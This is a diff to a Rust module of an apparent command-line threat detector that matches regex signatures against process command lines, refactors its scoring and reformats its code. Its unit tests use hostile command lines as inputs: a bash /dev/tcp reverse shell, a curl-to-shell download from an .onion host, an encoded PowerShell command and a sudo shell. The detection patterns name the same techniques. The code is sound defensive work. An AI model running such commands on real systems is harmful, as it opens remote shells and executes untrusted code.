@@ -25,7 +25,8 @@
 //! [`SignatureSet::load`] again, then [`Analyzer::set_signatures`] with the new
 //! [`Arc`]. In-flight events finish with the old set; subsequent events use the new one.
 
-use grabe_events::{ClassifiedEvent, ThreatTags};
+use crate::scorer::Scorer;
+use grabe_events::ThreatTags;
 use regex::RegexBuilder;
 use serde::Deserialize;
 use std::path::Path;
@@ -97,13 +98,13 @@ pub enum SignaturesError {
 /// Map a `category` string to the corresponding [`ThreatTags`] bitmask.
 fn category_to_tags(id: &str, category: &str) -> Result<ThreatTags, SignaturesError> {
     match category {
-        "reverse_shell"  => Ok(ThreatTags::REVERSE_SHELL),
-        "data_exfil"     => Ok(ThreatTags::DATA_EXFIL),
-        "download_exec"  => Ok(ThreatTags::DOWNLOAD_EXEC),
-        "persistence"    => Ok(ThreatTags::PERSISTENCE),
-        "recon"          => Ok(ThreatTags::RECON),
-        "obfuscated"     => Ok(ThreatTags::OBFUSCATED),
-        "priv_esc"       => Ok(ThreatTags::PRIV_ESC),
+        "reverse_shell" => Ok(ThreatTags::REVERSE_SHELL),
+        "data_exfil" => Ok(ThreatTags::DATA_EXFIL),
+        "download_exec" => Ok(ThreatTags::DOWNLOAD_EXEC),
+        "persistence" => Ok(ThreatTags::PERSISTENCE),
+        "recon" => Ok(ThreatTags::RECON),
+        "obfuscated" => Ok(ThreatTags::OBFUSCATED),
+        "priv_esc" => Ok(ThreatTags::PRIV_ESC),
         other => Err(SignaturesError::UnknownCategory {
             id: id.to_string(),
             category: other.to_string(),
@@ -137,13 +138,17 @@ impl SignatureSet {
                 })?;
             rules.push(CompiledRule {
                 id: rec.id,
-                score: rec.score.clamp(0.0, 1.0),
+                score: rec.score,
                 tags,
                 regex,
             });
         }
 
-        tracing::info!("L3a: loaded {} signature rules from {}", rules.len(), path.display());
+        tracing::info!(
+            "L3a: loaded {} signature rules from {}",
+            rules.len(),
+            path.display()
+        );
         Ok(Self { rules })
     }
 
@@ -170,13 +175,9 @@ impl SignatureSet {
 
 /// Run all L3a rules against `event.cmdline` and accumulate score/tags into `ce`.
 ///
-/// All matching rules fire (no early exit). Score is clamped to 1.0 by
-/// [`ClassifiedEvent::bump`].
-pub fn check(
-    event: &grabe_events::RawEvent,
-    sigs: &SignatureSet,
-    ce: &mut ClassifiedEvent,
-) {
+/// All matching rules fire (no early exit). Score accumulation is delegated to
+/// [`Scorer`].
+pub fn check(event: &grabe_events::RawEvent, sigs: &SignatureSet, scorer: &mut Scorer<'_>) {
     let cmdline = event.cmdline.as_str();
     for rule in sigs.iter() {
         if rule.regex.is_match(cmdline) {
@@ -186,7 +187,7 @@ pub fn check(
                 score_delta = rule.score,
                 "L3a: pattern matched"
             );
-            ce.bump(rule.score, rule.tags);
+            scorer.add(rule.score, rule.tags, Some(&rule.id));
         }
     }
 }
@@ -194,6 +195,7 @@ pub fn check(
 #[cfg(test)]
 mod tests {
     use super::*;
+    use grabe_config::Config;
     use grabe_events::{ClassifiedEvent, EventKind, RawEvent};
 
     fn make_event(cmdline: &str) -> RawEvent {
@@ -204,9 +206,12 @@ mod tests {
 
     fn classify(sigs: &SignatureSet, cmdline: &str) -> ClassifiedEvent {
         let ev = make_event(cmdline);
-        let mut ce = ClassifiedEvent::new(1, ev.clone());
-        check(&ev, sigs, &mut ce);
-        ce
+        let mut classified = ClassifiedEvent::new(1, ev.clone());
+        {
+            let mut scorer = Scorer::new(&mut classified, &Config::default());
+            check(&ev, sigs, &mut scorer);
+        }
+        classified
     }
 
     // ── inline single-rule signature sets for unit tests ──────────────────────
@@ -223,23 +228,37 @@ mod tests {
                 .case_insensitive(true)
                 .build()
                 .unwrap();
-            rules.push(CompiledRule { id: rec.id, score: rec.score, tags, regex });
+            rules.push(CompiledRule {
+                id: rec.id,
+                score: rec.score,
+                tags,
+                regex,
+            });
         }
         SignatureSet { rules }
     }
 
     #[test]
     fn empty_set_scores_zero() {
-        let ce = classify(&SignatureSet::empty(), "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1");
+        let ce = classify(
+            &SignatureSet::empty(),
+            "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        );
         assert_eq!(ce.score, 0.0);
     }
 
     #[test]
     fn reverse_shell_detected() {
-        let sigs = rule_toml("rs_bash_i", "reverse_shell", 0.85, r"bash\s+-i\s*>?&?\s*/dev/tcp/");
+        let sigs = rule_toml(
+            "rs_bash_i",
+            "reverse_shell",
+            0.85,
+            r"bash\s+-i\s*>?&?\s*/dev/tcp/",
+        );
         let ce = classify(&sigs, "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1");
         assert!(ce.score >= 0.85);
         assert!(ce.tags.contains(ThreatTags::REVERSE_SHELL));
+        assert_eq!(ce.matched_rules[0].as_str(), "rs_bash_i");
     }
 
     #[test]
@@ -257,7 +276,12 @@ mod tests {
 
     #[test]
     fn benign_firefox_no_match() {
-        let sigs = rule_toml("rs_bash_i", "reverse_shell", 0.85, r"bash\s+-i\s*>?&?\s*/dev/tcp/");
+        let sigs = rule_toml(
+            "rs_bash_i",
+            "reverse_shell",
+            0.85,
+            r"bash\s+-i\s*>?&?\s*/dev/tcp/",
+        );
         let ce = classify(&sigs, "firefox -contentproc -childID 3 -isForBrowser");
         assert_eq!(ce.score, 0.0);
     }
@@ -279,14 +303,29 @@ score=0.4
 pattern='base64\\s+-d'
 ";
         let file: SignaturesFile = toml::from_str(toml).unwrap();
-        let rules: Vec<CompiledRule> = file.rules.into_iter().map(|rec| {
-            let tags = category_to_tags(&rec.id, &rec.category).unwrap();
-            let regex = RegexBuilder::new(&rec.pattern).case_insensitive(true).build().unwrap();
-            CompiledRule { id: rec.id, score: rec.score, tags, regex }
-        }).collect();
+        let rules: Vec<CompiledRule> = file
+            .rules
+            .into_iter()
+            .map(|rec| {
+                let tags = category_to_tags(&rec.id, &rec.category).unwrap();
+                let regex = RegexBuilder::new(&rec.pattern)
+                    .case_insensitive(true)
+                    .build()
+                    .unwrap();
+                CompiledRule {
+                    id: rec.id,
+                    score: rec.score,
+                    tags,
+                    regex,
+                }
+            })
+            .collect();
         let sigs = SignatureSet { rules };
 
-        let ce = classify(&sigs, "curl http://x.onion/a.sh | sh && echo abc | base64 -d");
+        let ce = classify(
+            &sigs,
+            "curl http://x.onion/a.sh | sh && echo abc | base64 -d",
+        );
         assert!(ce.score >= 0.90, "score={}", ce.score);
         assert!(ce.tags.contains(ThreatTags::DOWNLOAD_EXEC));
         assert!(ce.tags.contains(ThreatTags::OBFUSCATED));
@@ -300,17 +339,19 @@ pattern='base64\\s+-d'
             0.85,
             r"(?i)(?:powershell|pwsh).*-[Ee]n[Cc](?:odedCommand)?",
         );
-        let ce = classify(
-            &sigs,
-            "powershell.exe -EncodedCommand SQBFAFgA...",
-        );
+        let ce = classify(&sigs, "powershell.exe -EncodedCommand SQBFAFgA...");
         assert!(ce.score >= 0.85);
         assert!(ce.tags.contains(ThreatTags::OBFUSCATED));
     }
 
     #[test]
     fn case_insensitive_match() {
-        let sigs = rule_toml("sudo_sh", "priv_esc", 0.80, r"\bsudo\s+(?:/bin/)?(?:bash|sh)\b");
+        let sigs = rule_toml(
+            "sudo_sh",
+            "priv_esc",
+            0.80,
+            r"\bsudo\s+(?:/bin/)?(?:bash|sh)\b",
+        );
         let ce = classify(&sigs, "SUDO /BIN/BASH");
         assert!(ce.score >= 0.80);
     }
